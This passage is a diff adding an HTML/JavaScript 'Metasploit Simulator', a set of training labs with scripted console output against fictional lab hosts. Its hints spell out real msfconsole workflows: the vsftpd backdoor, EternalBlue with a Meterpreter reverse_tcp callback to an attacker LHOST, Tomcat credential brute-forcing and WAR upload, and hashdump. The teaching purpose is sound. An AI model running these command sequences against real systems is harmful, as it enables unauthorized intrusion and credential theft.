@@ -1,0 +1,230 @@
+<!DOCTYPE html>
+<html lang="en"><head><meta charset="UTF-8"><title>Metasploit Simulator – Training Labs</title>
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<style>
+:root{--bg:#0d1117;--pn:#161b22;--bd:#30363d;--tx:#c9d1d9;--mu:#8b949e;--ac:#58a6ff;--ok:#3fb950;--wa:#d29922;--er:#f85149}
+*{box-sizing:border-box}body{margin:0;font-family:Segoe UI,Arial,sans-serif;background:var(--bg);color:var(--tx);height:100vh;display:flex;flex-direction:column}
+header{padding:10px 16px;background:var(--pn);border-bottom:1px solid var(--bd);display:flex;justify-content:space-between;align-items:center}
+header h1{font-size:18px;margin:0}header small{color:var(--wa)}
+.wrap{flex:1;display:flex;min-height:0}
+aside{width:380px;background:var(--pn);border-right:1px solid var(--bd);overflow-y:auto;padding:14px}
+main{flex:1;display:flex;flex-direction:column;min-width:0}
+.labs button{display:block;width:100%;text-align:left;margin:3px 0;padding:8px;background:#21262d;color:var(--tx);border:1px solid var(--bd);border-radius:6px;cursor:pointer}
+.labs button.act{border-color:var(--ac)}.labs button.done::after{content:" ✔";color:var(--ok)}
+h2{font-size:16px;color:var(--ac);margin:14px 0 6px}.scen{font-size:13px;color:var(--mu);background:#0d1117;padding:8px;border-radius:6px;border-left:3px solid var(--wa)}
+ol.obj{padding-left:20px;font-size:13px}ol.obj li{margin:6px 0}ol.obj li.ok{color:var(--ok);text-decoration:line-through}
+.btn{padding:6px 10px;margin:4px 4px 0 0;background:#238636;color:#fff;border:0;border-radius:6px;cursor:pointer;font-size:12px}.btn.g{background:#30363d}
+.hint{font-size:12px;background:#1f2a1f;border:1px solid #2e4d2e;padding:8px;border-radius:6px;margin-top:6px;display:none;font-family:Consolas,monospace}
+.learn{font-size:12.5px;line-height:1.45;background:#10223a;border:1px solid #1f3d63;padding:8px;border-radius:6px}
+#term{flex:1;overflow-y:auto;padding:12px;font-family:Consolas,Menlo,monospace;font-size:13.5px;white-space:pre-wrap;background:#000}
+.inl{display:flex;background:#000;padding:6px 12px;border-top:1px solid var(--bd);font-family:Consolas,monospace}
+.inl span{color:var(--er);margin-right:6px;white-space:nowrap}#cmd{flex:1;background:transparent;border:0;color:#fff;font:inherit;outline:none}
+.r{color:var(--er)}.g{color:var(--ok)}.y{color:var(--wa)}.b{color:var(--ac)}.m{color:var(--mu)}
+.quiz{font-size:13px}.quiz label{display:block;margin:3px 0;cursor:pointer}.fb{font-size:12px;margin-top:4px}
+#bar{height:6px;background:#21262d;border-radius:3px;margin:6px 0}#bar div{height:100%;background:var(--ok);border-radius:3px;width:0}
+.toast{position:fixed;bottom:70px;right:20px;background:var(--ok);color:#000;padding:10px 14px;border-radius:6px;display:none;font-weight:600}
+</style></head><body>
+<header><h1>🛡️ Metasploit Simulator <span class="m" style="font-size:13px">| Cyber Training Labs</span></h1>
+<small>⚠ SIMULATED ENVIRONMENT – no real network traffic, exploits, or systems. Use real tools only with written authorization.</small></header>
+<div class="wrap"><aside>
+<div class="m" style="font-size:12px">Overall progress</div><div id="bar"><div></div></div>
+<div class="labs" id="labs"></div><div id="panel"></div></aside>
+<main><div id="term"></div><div class="inl"><span id="prompt">msf6 &gt;</span><input id="cmd" autocomplete="off" autofocus spellcheck="false"></div></main></div>
+<div class="toast" id="toast"></div>
+<script>
+// ---------------- Simulated world ----------------
+const HOSTS={
+ "10.10.10.5":{os:"Linux (Ubuntu 8.04)",name:"legacy-ftp",svc:[[21,"ftp","vsftpd 2.3.4"],[22,"ssh","OpenSSH 4.7p1"],[80,"http","Apache 2.2.8"],[139,"netbios-ssn","Samba 3.x"]]},
+ "10.10.10.20":{os:"Windows Server 2008 R2",name:"FILESRV01",svc:[[135,"msrpc","Microsoft RPC"],[139,"netbios-ssn","NetBIOS"],[445,"microsoft-ds","SMBv1 (Windows 2008 R2)"],[3389,"ms-wbt-server","RDP"]]},
+ "10.10.10.30":{os:"Linux (Ubuntu 22.04)",name:"web-app",svc:[[22,"ssh","OpenSSH 8.9p1"],[8080,"http","Apache Tomcat 9.0.30 (Manager exposed)"]]},
+ "10.10.10.40":{os:"Windows Server 2022",name:"DC01 (patched)",svc:[[53,"domain","DNS"],[88,"kerberos","Kerberos"],[445,"microsoft-ds","SMBv3 (signing required)"]]}
+};
+const MODS={
+ "auxiliary/scanner/portscan/tcp":{type:"aux",desc:"TCP Port Scanner",opts:{RHOSTS:"",PORTS:"1-1000",THREADS:"1"},rank:"normal"},
+ "auxiliary/scanner/smb/smb_version":{type:"aux",desc:"SMB Version Detection",opts:{RHOSTS:"",THREADS:"1"},rank:"normal"},
+ "auxiliary/scanner/smb/smb_ms17_010":{type:"aux",desc:"MS17-010 SMB RCE Detection",opts:{RHOSTS:"",THREADS:"1"},rank:"normal"},
+ "auxiliary/scanner/ftp/ftp_version":{type:"aux",desc:"FTP Version Scanner",opts:{RHOSTS:"",RPORT:"21"},rank:"normal"},
+ "auxiliary/scanner/http/tomcat_mgr_login":{type:"aux",desc:"Tomcat Application Manager Login Utility",opts:{RHOSTS:"",RPORT:"8080",USER_FILE:"default_users.txt",PASS_FILE:"default_pass.txt"},rank:"normal"},
+ "exploit/unix/ftp/vsftpd_234_backdoor":{type:"exp",desc:"VSFTPD v2.3.4 Backdoor Command Execution",opts:{RHOSTS:"",RPORT:"21"},rank:"excellent",cve:"CVE-2011-2523",pay:["cmd/unix/interact"],target:"10.10.10.5",check:true},
+ "exploit/windows/smb/ms17_010_eternalblue":{type:"exp",desc:"MS17-010 EternalBlue SMB Remote Windows Kernel Pool Corruption",opts:{RHOSTS:"",RPORT:"445",LHOST:"",LPORT:"4444"},rank:"average",cve:"CVE-2017-0144",pay:["windows/x64/meterpreter/reverse_tcp","windows/x64/shell/reverse_tcp"],target:"10.10.10.20",check:true},
+ "exploit/multi/http/tomcat_mgr_upload":{type:"exp",desc:"Apache Tomcat Manager Authenticated Upload Code Execution",opts:{RHOSTS:"",RPORT:"8080",HttpUsername:"",HttpPassword:"",LHOST:"",LPORT:"4444"},rank:"excellent",cve:"CVE-2009-3843 (default creds)",pay:["java/meterpreter/reverse_tcp","java/shell_reverse_tcp"],target:"10.10.10.30",check:true}
+};
+const ATTACKER="10.10.10.99";
+let S={mod:null,opts:{},g:{},payload:null,hosts:{},sessions:[],cur:null,hist:[],hi:0,lab:0,done:{},flags:new Set()};
+try{const sv=JSON.parse(localStorage.getItem("msfsim")||"{}");S.done=sv.done||{}}catch(e){}
+
+// ---------------- Labs ----------------
+const LABS=[
+{t:"Lab 1 – Console Orientation",scen:"You are a new analyst on the red-team training range. Get comfortable with msfconsole: find modules, read their documentation, and understand module types.",
+ learn:"Metasploit modules: <b>exploit</b> (delivers code via a vulnerability), <b>auxiliary</b> (scanning/fuzzing, no payload), <b>payload</b> (what runs after exploit), <b>post</b> (actions after access). Always run <code>info</code> before using a module.",
+ obj:[["Display the help menu","help"],["Search for modules related to vsftpd","search_vsftpd"],["Select the vsftpd backdoor exploit (use ...)","use_vsftpd"],["Read the module documentation with info","info"],["Display the module options","showopt"],["Leave the module context with back","back"]],
+ hints:["help","search vsftpd","use exploit/unix/ftp/vsftpd_234_backdoor  (or: use 0)","info","show options","back"],
+ quiz:{q:"Which module type performs scanning without delivering a payload?",a:["exploit","auxiliary","payload","encoder"],c:1,e:"Auxiliary modules scan, fuzz and enumerate but do not deliver payloads."}},
+{t:"Lab 2 – Reconnaissance & the Database",scen:"Scope: 10.10.10.0/24 (lab range only). Discover live hosts and services and store them in the Metasploit database.",
+ learn:"<code>db_nmap</code> runs Nmap and saves results into the workspace. <code>hosts</code> and <code>services</code> query those results. Recon before exploitation — and confirm scope first.",
+ obj:[["Check database status (db_status)","dbstatus"],["Scan the range with db_nmap -sV","nmap"],["List discovered hosts","hosts"],["List discovered services","services"],["Filter services for port 445 (services -p 445)","svc445"]],
+ hints:["db_status","db_nmap -sV 10.10.10.0/24","hosts","services","services -p 445"],
+ quiz:{q:"Which host appears to be running a known-backdoored FTP service?",a:["10.10.10.5","10.10.10.20","10.10.10.30","10.10.10.40"],c:0,e:"vsftpd 2.3.4 on 10.10.10.5 — this release was distributed with a malicious backdoor in 2011."}},
+{t:"Lab 3 – First Exploit: vsftpd 2.3.4",scen:"10.10.10.5 runs vsftpd 2.3.4. Verify it is vulnerable, then exploit it to obtain a shell and capture the flag.",
+ learn:"Workflow: <b>use → info → show options → set RHOSTS → check → exploit</b>. <code>check</code> tests vulnerability without full exploitation where supported — prefer it first.",
+ obj:[["Use the vsftpd backdoor exploit","use_vsftpd"],["Set RHOSTS to 10.10.10.5","rhost5"],["Run check","check5"],["Run exploit","shell5"],["In the shell, run id","id"],["Read /root/flag.txt","flag1"]],
+ hints:["use exploit/unix/ftp/vsftpd_234_backdoor","set RHOSTS 10.10.10.5","check","exploit","id","cat /root/flag.txt"],
+ quiz:{q:"What is the BEST remediation for this finding?",a:["Block port 22","Upgrade/replace vsftpd from a verified source and restrict FTP exposure","Change the root password","Disable ICMP"],c:1,e:"Replace the compromised build with a verified package, and remove FTP exposure if not needed."}},
+{t:"Lab 4 – EternalBlue & Payloads",scen:"FILESRV01 (10.10.10.20) exposes SMBv1. Confirm MS17-010 with a scanner, configure a Meterpreter reverse payload, and exploit. Also verify DC01 (10.10.10.40) is NOT vulnerable.",
+ learn:"A <b>reverse</b> payload makes the target connect back to <b>LHOST:LPORT</b> (your machine, "+ATTACKER+"). Staged payloads (with '/') download the rest after connecting. Note EternalBlue is ranked <i>average</i> — it can crash targets; never run it against production.",
+ obj:[["Use auxiliary/scanner/smb/smb_ms17_010","usems17scan"],["Scan 10.10.10.20 and 10.10.10.40 (set RHOSTS with both, run)","scan17"],["Use the EternalBlue exploit","useeb"],["Set RHOSTS 10.10.10.20","rhost20"],["Set payload windows/x64/meterpreter/reverse_tcp","payeb"],["Set LHOST "+ATTACKER,"lhost"],["Exploit and get a Meterpreter session","met"]],
+ hints:["use auxiliary/scanner/smb/smb_ms17_010","set RHOSTS 10.10.10.20 10.10.10.40  → run","use exploit/windows/smb/ms17_010_eternalblue","set RHOSTS 10.10.10.20","set PAYLOAD windows/x64/meterpreter/reverse_tcp","set LHOST "+ATTACKER,"exploit"],
+ quiz:{q:"In a reverse_tcp payload, what should LHOST be?",a:["The target's IP","The attacker/listener IP","The DNS server","127.0.0.1 always"],c:1,e:"LHOST is where the payload calls back — your listening machine."}},
+{t:"Lab 5 – Post-Exploitation & Sessions",scen:"You have Meterpreter on FILESRV01. Enumerate the host, manage sessions, and gather evidence for the report. Then think like a defender.",
+ learn:"Meterpreter runs in memory. Key commands: <code>sysinfo</code>, <code>getuid</code>, <code>ps</code>, <code>hashdump</code>, <code>background</code>. <code>sessions -l</code> lists sessions; <code>sessions -i N</code> interacts. Defenders detect this via EDR, SMB anomalies (Event IDs, IDS signatures for MS17-010), and unusual outbound connections.",
+ obj:[["Interact with the Meterpreter session (sessions -i)","inter"],["Run sysinfo","sysinfo"],["Run getuid","getuid"],["List processes (ps)","ps"],["Dump password hashes (simulated)","hash"],["Background the session","bg"],["List sessions (sessions -l)","sessl"]],
+ hints:["sessions -i 2  (use the ID shown in 'sessions')","sysinfo","getuid","ps","hashdump","background","sessions -l"],
+ quiz:{q:"Which control would MOST effectively have prevented this compromise?",a:["Stronger wallpaper policy","Applying MS17-010 patch and disabling SMBv1","Longer screen lock","Renaming Administrator"],c:1,e:"Patching MS17-010 and disabling SMBv1 eliminates the vulnerability."}},
+{t:"Lab 6 – Challenge: Tomcat Manager",scen:"CHALLENGE (fewer hints): web-app (10.10.10.30) exposes Tomcat Manager on 8080. Find valid credentials with an auxiliary module, then use them to deploy a payload and capture the flag in /opt/tomcat/flag.txt.",
+ learn:"Default/weak credentials are among the most common findings. Brute-forcing must be in scope and rate-limited in real engagements — it can lock accounts.",
+ obj:[["Brute-force Tomcat Manager logins","tclogin"],["Use the tomcat_mgr_upload exploit","usetc"],["Set HttpUsername / HttpPassword to the found creds","tccreds"],["Exploit to get a session","tcsess"],["Read the flag (cat /opt/tomcat/flag.txt)","flag3"]],
+ hints:["search tomcat","use auxiliary/scanner/http/tomcat_mgr_login → set RHOSTS 10.10.10.30 → run","use exploit/multi/http/tomcat_mgr_upload","set HttpUsername tomcat / set HttpPassword s3cret (+ RHOSTS, LHOST)","exploit → cat /opt/tomcat/flag.txt"],
+ quiz:{q:"What should the report recommend?",a:["Nothing, it's internal","Remove default creds, restrict Manager to admin network, enforce MFA/strong passwords","Move to port 8081","Disable logging"],c:1,e:"Eliminate default credentials and restrict management interfaces."}}
+];
+
+// ---------------- UI ----------------
+const T=document.getElementById("term"),C=document.getElementById("cmd"),P=document.getElementById("prompt");
+function out(h){T.innerHTML+=h+"\n";T.scrollTop=T.scrollHeight}
+function esc(s){return s.replace(/[&<>]/g,c=>({"&":"&amp;","<":"&lt;",">":"&gt;"}[c]))}
+function toast(m){const t=document.getElementById("toast");t.textContent=m;t.style.display="block";setTimeout(()=>t.style.display="none",2200)}
+function save(){localStorage.setItem("msfsim",JSON.stringify({done:S.done}))}
+function hit(f){if(S.flags.has(f))return;S.flags.add(f);const L=LABS[S.lab];if(L.obj.some(o=>o[1]===f)){toast("✔ Objective complete");renderPanel()}
+ if(L.obj.every(o=>S.flags.has(o[1]))&&!S.done[S.lab]){S.done[S.lab]=1;save();renderLabs();out('<span class="g">[★] '+L.t+' objectives complete! Answer the knowledge check in the side panel.</span>')}}
+function renderLabs(){document.getElementById("labs").innerHTML=LABS.map((l,i)=>`<button class="${i==S.lab?'act':''} ${S.done[i]?'done':''}" onclick="selLab(${i})">${l.t}</button>`).join("");
+ document.querySelector("#bar div").style.width=(Object.keys(S.done).length/LABS.length*100)+"%"}
+function renderPanel(){const L=LABS[S.lab];document.getElementById("panel").innerHTML=`<h2>${L.t}</h2><div class="scen">${L.scen}</div><h2>📘 Concept</h2><div class="learn">${L.learn}</div>
+<h2>🎯 Objectives</h2><ol class="obj">${L.obj.map((o,i)=>`<li class="${S.flags.has(o[1])?'ok':''}">${o[0]}<div class="hint" id="h${i}">${esc(L.hints[i])}</div></li>`).join("")}</ol>
+<button class="btn g" onclick="nextHint()">💡 Hint for next step</button><button class="btn g" onclick="resetLab()">↺ Reset lab</button>
+<h2>🧠 Knowledge Check</h2><div class="quiz"><b>${L.quiz.q}</b>${L.quiz.a.map((a,i)=>`<label><input type="radio" name="q" value="${i}"> ${a}</label>`).join("")}
+<button class="btn" onclick="ans()">Submit</button><div class="fb" id="fb"></div></div>`}
+function nextHint(){const L=LABS[S.lab];const i=L.obj.findIndex(o=>!S.flags.has(o[1]));if(i>=0)document.getElementById("h"+i).style.display="block"}
+function ans(){const L=LABS[S.lab],v=document.querySelector('input[name=q]:checked'),f=document.getElementById("fb");if(!v)return;
+ f.innerHTML=(+v.value===L.quiz.c?'<span class="g">✔ Correct. </span>':'<span class="r">✘ Not quite. </span>')+L.quiz.e}
+function selLab(i){S.lab=i;S.flags=new Set();renderLabs();renderPanel();out('\n<span class="y">=== Switched to '+LABS[i].t+' ===</span>')}
+function resetLab(){S={...S,mod:null,opts:{},payload:null,sessions:[],cur:null,flags:new Set()};if(S.lab>=2)prescan();setPrompt();renderPanel();T.innerHTML="";banner()}
+function prescan(){for(const ip in HOSTS)S.hosts[ip]=1}
+function setPrompt(){if(S.cur){const s=S.sessions[S.cur-1];P.textContent=s.type==="meterpreter"?"meterpreter >":"$ ";P.style.color=s.type==="meterpreter"?"#58a6ff":"#3fb950"}
+ else{P.textContent=S.mod?`msf6 ${MODS[S.mod].type==="exp"?"exploit":"auxiliary"}(${S.mod.split("/").slice(1).join("/")}) >`:"msf6 >";P.style.color="#f85149"}}
+function banner(){out(`<span class="b">
+      =[ metasploit v6.x-SIMULATOR                         ]
++ -- --=[ ${Object.keys(MODS).length} training modules  -  safe sandbox mode        ]
++ -- --=[ Attacker IP (LHOST): ${ATTACKER}                  ]</span>
+<span class="m">Type 'help' to begin. Pick a lab on the left. Tab = autocomplete, ↑/↓ = history.</span>`)}
+
+// ---------------- Command engine ----------------
+function opt(k){return S.opts[k]??S.g[k]??""}
+function table(rows,head){const w=head.map((h,i)=>Math.max(h.length,...rows.map(r=>String(r[i]).length)));
+ const f=r=>"  "+r.map((c,i)=>String(c).padEnd(w[i])).join("  ");return f(head)+"\n"+f(w.map(n=>"-".repeat(n)))+"\n"+rows.map(f).join("\n")}
+function run(line){const raw=line.trim();if(!raw)return;out('<span style="color:'+P.style.color+'">'+esc(P.textContent)+'</span> '+esc(raw));
+ S.hist.push(raw);S.hi=S.hist.length;const a=raw.split(/\s+/),c=a[0].toLowerCase();
+ if(S.cur)return sessCmd(a,c,raw);
+ switch(c){
+ case "help":case "?":hit("help");out(`<span class="y">Core</span>   help, clear, banner, exit
+<span class="y">Modules</span> search &lt;term&gt;, use &lt;module|#&gt;, info, show options|payloads|targets, set/setg/unset &lt;OPT&gt; &lt;val&gt;, back
+<span class="y">Run</span>     check, run, exploit
+<span class="y">DB</span>      db_status, db_nmap &lt;args&gt; &lt;range&gt;, hosts, services [-p port], vulns
+<span class="y">Sessions</span> sessions [-l | -i N]`);break;
+ case "clear":T.innerHTML="";break;case "banner":banner();break;
+ case "exit":out('<span class="m">(Simulator: refresh the page to restart.)</span>');break;
+ case "search":{const q=a.slice(1).join(" ").toLowerCase();if(!q){out("Usage: search <term>");break}
+  const r=Object.keys(MODS).filter(m=>m.includes(q)||MODS[m].desc.toLowerCase().includes(q));S.last=r;
+  if(q.includes("vsftpd"))hit("search_vsftpd");
+  out(r.length?"\nMatching Modules\n================\n"+table(r.map((m,i)=>[i,m,MODS[m].rank,MODS[m].check?"Yes":"No",MODS[m].desc]),["#","Name","Rank","Check","Description"]):"[-] No results");break}
+ case "use":{let m=a[1];if(/^\d+$/.test(m)&&S.last)m=S.last[+m];if(!MODS[m]){const f=Object.keys(MODS).filter(x=>x.endsWith(m||"#"));m=f[0]}
+  if(!MODS[m]){out('<span class="r">[-] No results from search / invalid module</span>');break}
+  S.mod=m;S.opts={...MODS[m].opts};S.payload=MODS[m].pay?MODS[m].pay[0]:null;
+  if(S.payload&&S.payload.includes("reverse"))out('<span class="b">[*] No payload configured, defaulting to '+S.payload+'</span>');
+  if(m.includes("vsftpd"))hit("use_vsftpd");if(m.endsWith("smb_ms17_010"))hit("usems17scan");if(m.includes("eternalblue"))hit("useeb");if(m.includes("tomcat_mgr_upload"))hit("usetc");setPrompt();break}
+ case "back":S.mod=null;hit("back");setPrompt();break;
+ case "info":{if(!S.mod){out("[-] No module selected");break}const M=MODS[S.mod];hit("info");
+  out(`\n       Name: ${M.desc}\n     Module: ${S.mod}\n       Rank: ${M.rank}${M.cve?"\n References: "+M.cve:""}\n\nDescription:\n  Simulated module for training. ${M.type==="exp"?"Exploits a known vulnerability on a lab target to deliver a payload.":"Gathers information without delivering a payload."}\n\nBasic options:\n`+table(Object.keys(M.opts).map(k=>[k,opt(k),"yes"]),["Name","Current Setting","Required"]));break}
+ case "show":{const w=(a[1]||"").toLowerCase();if(!S.mod&&w!=="exploits"){out("[-] No module selected");break}
+  if(w==="options"){hit("showopt");out("\nModule options ("+S.mod+"):\n\n"+table(Object.keys(S.opts).map(k=>[k,opt(k),"yes"]),["Name","Current Setting","Required"])+(S.payload?"\n\nPayload: "+S.payload:""))}
+  else if(w==="payloads"){const p=MODS[S.mod].pay;out(p?table(p.map((x,i)=>[i,"payload/"+x]),["#","Name"]):"[-] No payloads for auxiliary modules")}
+  else if(w==="targets")out("  0  Automatic Target");else out("Usage: show options|payloads|targets");break}
+ case "set":case "setg":{if(a.length<3){out("Usage: set OPTION value");break}const k=a[1].toUpperCase()==="PAYLOAD"?"PAYLOAD":a[1],v=a.slice(2).join(" ");
+  if(k==="PAYLOAD"){const p=v.replace(/^payload\//,"");if(!S.mod||!MODS[S.mod].pay||!MODS[S.mod].pay.includes(p)){out('<span class="r">[-] Incompatible payload. Try: show payloads</span>');break}S.payload=p;if(p==="windows/x64/meterpreter/reverse_tcp")hit("payeb");}
+  else{const key=Object.keys(S.opts).find(o=>o.toLowerCase()===k.toLowerCase())||k.toUpperCase();if(c==="setg")S.g[key]=v;else S.opts[key]=v;
+   if(key==="RHOSTS"){if(v==="10.10.10.5")hit("rhost5");if(v==="10.10.10.20")hit("rhost20")}if(key==="LHOST"&&v===ATTACKER)hit("lhost");
+   if(opt("HttpUsername")==="tomcat"&&opt("HttpPassword")==="s3cret")hit("tccreds");}
+  out(k+" => "+v);break}
+ case "unset":delete S.opts[a[1]];out("Unsetting "+a[1]+"...");break;
+ case "db_status":hit("dbstatus");out('[*] Connected to msf. Connection type: postgresql (simulated).');break;
+ case "db_nmap":{const rng=a[a.length-1];if(!/^10\.10\.10\./.test(rng)){out('<span class="r">[-] OUT OF SCOPE. Only 10.10.10.0/24 is authorized in this lab.</span>');break}
+  const ips=rng.endsWith("/24")?Object.keys(HOSTS):Object.keys(HOSTS).filter(i=>i===rng);out("[*] Nmap: Starting Nmap ( https://nmap.org )");
+  ips.forEach(ip=>{S.hosts[ip]=1;out(`[*] Nmap: Nmap scan report for ${ip}`);HOSTS[ip].svc.forEach(s=>out(`[*] Nmap: ${(s[0]+"/tcp").padEnd(9)} open  ${s[1].padEnd(14)} ${a.includes("-sV")?s[2]:""}`))});
+  out(`[*] Nmap: Done: ${ips.length} IP addresses (${ips.length} hosts up)`);if(rng.endsWith("/24")&&a.includes("-sV"))hit("nmap");break}
+ case "hosts":{const h=Object.keys(S.hosts);hit("hosts");out(h.length?"\nHosts\n=====\n"+table(h.map(i=>[i,HOSTS[i].name,HOSTS[i].os]),["address","name","os_name"]):"[*] No hosts. Run db_nmap first.");break}
+ case "services":{let rows=[];Object.keys(S.hosts).forEach(i=>HOSTS[i].svc.forEach(s=>rows.push([i,s[0],"tcp",s[1],s[2]])));
+  if(a[1]==="-p"){rows=rows.filter(r=>String(r[1])===a[2]);if(a[2]==="445")hit("svc445")}else hit("services");
+  out(rows.length?"\nServices\n========\n"+table(rows,["host","port","proto","name","info"]):"[*] No services.");break}
+ case "vulns":out(S.flags.has("scan17")?table([["10.10.10.20","MS17-010 SMB RCE","CVE-2017-0144"]],["host","name","refs"]):"[*] No vulns recorded yet.");break;
+ case "check":case "run":case "exploit":return execMod(c);
+ case "sessions":{if(a[1]==="-i"){const n=+a[2];if(!S.sessions[n-1]||!S.sessions[n-1].alive){out("[-] Invalid session id");break}S.cur=n;
+   if(S.sessions[n-1].type==="meterpreter")hit("inter");out("[*] Starting interaction with "+n+"...");setPrompt()}
+  else{if(a[1]==="-l")hit("sessl");const l=S.sessions.filter(s=>s.alive);out(l.length?"\nActive sessions\n===============\n"+table(l.map(s=>[s.id,s.type,s.info,`${ATTACKER}:4444 -> ${s.ip}`]),["Id","Type","Information","Connection"]):"No active sessions.")}break}
+ default:out('<span class="r">[-] Unknown command: '+esc(c)+'.</span> Type <b>help</b>.')}}
+
+function execMod(c){if(!S.mod){out("[-] No module selected");return}const M=MODS[S.mod],rh=opt("RHOSTS");
+ if(!rh){out('<span class="r">[-] Msf::OptionValidateError One or more options failed to validate: RHOSTS.</span>');return}
+ if(!rh.split(/[\s,]+/).every(i=>/^10\.10\.10\./.test(i))){out('<span class="r">[-] OUT OF SCOPE target. Authorized range: 10.10.10.0/24</span>');return}
+ const seq=[],add=(t,d=350)=>seq.push([t,d]);
+ if(c==="check"){if(!M.check){out("[-] Check not supported");return}
+  rh===M.target?(add(`<span class="g">[+] ${rh}:${opt("RPORT")} - The target is vulnerable.</span>`),S.lab===2&&rh==="10.10.10.5"&&hit("check5")):add(`[*] ${rh}:${opt("RPORT")} - The target is not exploitable.`)}
+ else if(M.type==="aux"){rh.split(/[\s,]+/).forEach(ip=>{const H=HOSTS[ip];if(!H){add(`[-] ${ip} - Host unreachable`);return}
+   if(S.mod.endsWith("smb_ms17_010"))add(ip==="10.10.10.20"?`<span class="g">[+] ${ip}:445 - Host is likely VULNERABLE to MS17-010! - Windows Server 2008 R2 Standard 7601 SP1 x64</span>`:ip==="10.10.10.40"?`[-] ${ip}:445 - Host does NOT appear vulnerable.`:`[-] ${ip}:445 - Connection refused`);
+   else if(S.mod.endsWith("smb_version"))add(H.svc.some(s=>s[0]===445)?`[+] ${ip}:445 - ${H.svc.find(s=>s[0]===445)[2]} (${H.os})`:`[-] ${ip}:445 - closed`);
+   else if(S.mod.endsWith("ftp_version"))add(H.svc.some(s=>s[0]===21)?`[+] ${ip}:21 - FTP Banner: '220 (${H.svc[0][2]})'`:`[-] ${ip}:21 - closed`);
+   else if(S.mod.includes("tomcat_mgr_login")){if(ip!=="10.10.10.30"){add("[-] No Tomcat on "+ip);return}
+    ["admin:admin","admin:tomcat","tomcat:tomcat","root:root"].forEach(x=>add(`[-] ${ip}:8080 - LOGIN FAILED: ${x} (Incorrect)`,150));add(`<span class="g">[+] ${ip}:8080 - Login Successful: tomcat:s3cret</span>`);seq.push([()=>hit("tclogin"),0])}
+   else if(S.mod.includes("portscan"))H.svc.forEach(s=>add(`[+] ${ip}:${s[0]} - TCP OPEN`,120))});
+  add("[*] Scanned "+rh.split(/[\s,]+/).length+" host(s) (100% complete)");add("[*] Auxiliary module execution completed");
+  if(S.mod.endsWith("smb_ms17_010")&&rh.includes("10.10.10.20")&&rh.includes("10.10.10.40"))seq.push([()=>hit("scan17"),0])}
+ else{const rev=S.payload&&S.payload.includes("reverse");
+  if(rev&&opt("LHOST")!==ATTACKER){out(`<span class="r">[-] Exploit failed: LHOST is not set to a valid local address. Your attacker IP is ${ATTACKER}.</span>`);return}
+  if(S.mod.includes("tomcat")&&!(opt("HttpUsername")==="tomcat"&&opt("HttpPassword")==="s3cret")){add("[*] Retrieving session ID and CSRF token...");add('<span class="r">[-] Exploit aborted: Unable to access the Tomcat Manager (401 Unauthorized). Find valid credentials first.</span>')}
+  else if(rh!==M.target){add(rev?`[*] Started reverse TCP handler on ${ATTACKER}:4444`:"");add(`[*] ${rh} - Running exploit...`);add(`<span class="r">[-] ${rh} - Exploit failed: target not vulnerable.</span>`);add("[*] Exploit completed, but no session was created.")}
+  else{if(rev)add(`[*] Started reverse TCP handler on ${ATTACKER}:4444`);
+   if(S.mod.includes("vsftpd")){add(`[*] ${rh}:21 - Banner: 220 (vsFTPd 2.3.4)`);add(`[*] ${rh}:21 - USER: 331 Please specify the password.`);add(`<span class="g">[+] ${rh}:21 - Backdoor service has been spawned, handling...</span>`);add(`<span class="g">[+] ${rh}:21 - UID: uid=0(root) gid=0(root)</span>`)}
+   else if(S.mod.includes("eternal")){["Using auxiliary/scanner/smb/smb_ms17_010 as check","10.10.10.20:445 - Host is likely VULNERABLE to MS17-010!","Connecting to target for exploitation.","Connection established for exploitation.","Trying exploit with 12 Groom Allocations.","Sending all but last fragment of exploit packet","Starting non-paged pool grooming","Sending SMBv2 buffers","Sending final SMBv2 buffers.","Sending last fragment of exploit packet!","Receiving response from exploit packet"].forEach(x=>add("[*] "+x,250));
+    add('<span class="g">[+] 10.10.10.20:445 - ETERNALBLUE overwrite completed successfully (0xC000000D)!</span>');add("[*] Sending stage (200774 bytes) to 10.10.10.20")}
+   else{add("[*] Retrieving session ID and CSRF token...");add("[*] Uploading and deploying payload WAR...");add("[*] Executing payload...");add("[*] Sending stage (58829 bytes) to 10.10.10.30");add("[*] Undeploying payload...")}
+   seq.push([()=>{const met=S.payload&&S.payload.includes("meterpreter"),id=S.sessions.length+1;
+    const s={id,ip:rh,type:met?"meterpreter":"shell",alive:true,info:met?(rh==="10.10.10.20"?"NT AUTHORITY\\SYSTEM @ FILESRV01":"tomcat @ web-app"):"root @ legacy-ftp"};S.sessions.push(s);
+    out(`<span class="g">[*] ${met?"Meterpreter":"Command shell"} session ${id} opened (${ATTACKER}:4444 -> ${rh}:${49100+id}) at ${new Date().toISOString().replace("T"," ").slice(0,19)}</span>`);
+    if(rh==="10.10.10.5")hit("shell5");if(rh==="10.10.10.20"&&met)hit("met");if(rh==="10.10.10.30")hit("tcsess");
+    S.cur=id;setPrompt()},0])}}
+ C.disabled=true;let i=0;(function step(){if(i>=seq.length){C.disabled=false;C.focus();return}const[x,d]=seq[i++];if(typeof x==="function")x();else if(x)out(x);setTimeout(step,d)})()}
+
+function sessCmd(a,c,raw){const s=S.sessions[S.cur-1];
+ if(c==="background"||c==="bg"){out("[*] Backgrounding session "+s.id+"...");S.cur=null;hit("bg");setPrompt();return}
+ if(c==="exit"){s.alive=false;out("[*] Session "+s.id+" closed.");S.cur=null;setPrompt();return}
+ if(s.type==="meterpreter"){const win=s.ip==="10.10.10.20";switch(c){
+  case "help":out("sysinfo, getuid, ps, hashdump, pwd, ls, cat &lt;file&gt;, ipconfig, shell(disabled), background, exit");break;
+  case "sysinfo":hit("sysinfo");out(win?"Computer        : FILESRV01\nOS              : Windows Server 2008 R2 (6.1 Build 7601, Service Pack 1).\nArchitecture    : x64\nDomain          : TRAINING\nLogged On Users : 2\nMeterpreter     : x64/windows":"Computer    : web-app\nOS          : Linux 5.15.0 (amd64)\nMeterpreter : java/linux");break;
+  case "getuid":hit("getuid");out("Server username: "+(win?"NT AUTHORITY\\SYSTEM":"tomcat"));break;
+  case "ps":hit("ps");out(table(win?[[4,0,"System","x64"],[488,4,"smss.exe","x64"],[612,600,"lsass.exe","x64"],[1024,612,"svchost.exe","x64"],[2210,1024,"spoolsv.exe","x64"],[3120,2990,"explorer.exe","x64"]]:[[1,0,"systemd","x64"],[812,1,"java","x64"]],["PID","PPID","Name","Arch"]));break;
